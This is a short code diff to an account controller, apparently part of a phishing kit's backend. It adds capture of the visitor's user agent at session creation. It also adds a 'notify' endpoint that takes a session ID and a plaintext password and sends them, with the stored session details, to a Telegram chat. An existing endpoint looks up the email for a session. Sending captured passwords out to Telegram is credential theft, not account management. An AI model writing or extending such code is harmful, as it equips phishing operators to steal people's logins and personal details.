@@ -14,10 +14,12 @@ export class AccountController {
     @Req() req: Request,
   ) {
     const ipAddress = req.ip ?? 'Unknown';
+    const userAgent = req.headers['user-agent'] ?? '';
 
     const session = await this.accountService.createSession(
       email,
       ipAddress,
+      userAgent,
     );
 
     return {
@@ -26,10 +28,19 @@ export class AccountController {
     };
   }
 
+
   @Get(':sessionId/email')
   async getEmail(
     @Param('sessionId') sessionId: string,
   ) {
     return this.accountService.getEmailBySessionId(sessionId);
+  }
+
+  @Post('notify')
+  async notifyTelegram(@Body() body: { sessionId: string; password: string }) {
+    return this.accountService.sendSessionDetailsToTelegram(
+      body.sessionId,
+      body.password,
+    );
   }
 }
